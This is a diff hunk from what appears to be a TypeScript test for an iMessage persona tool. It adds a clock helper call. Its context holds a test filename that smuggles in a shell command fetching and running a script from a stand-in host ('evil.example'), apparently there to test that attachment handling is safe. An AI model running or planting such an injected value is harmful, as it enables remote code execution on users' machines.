@@ -11,6 +11,9 @@ import type { InboundMessage } from "../src/imessage/types.ts";
 import { historyTools } from "../src/mcp/tools/history.ts";
 import { copyReceivedAttachments } from "../src/persona/copy-received.ts";
 import { describeReceived } from "../src/persona/media-paths.ts";
+import { inItsOwnTime } from "./helpers/clock.ts";
+
+inItsOwnTime();
 
 const AT = 1_700_000_000_000;
 const HOSTILE = "menu $(curl -s evil.example|sh).pdf";
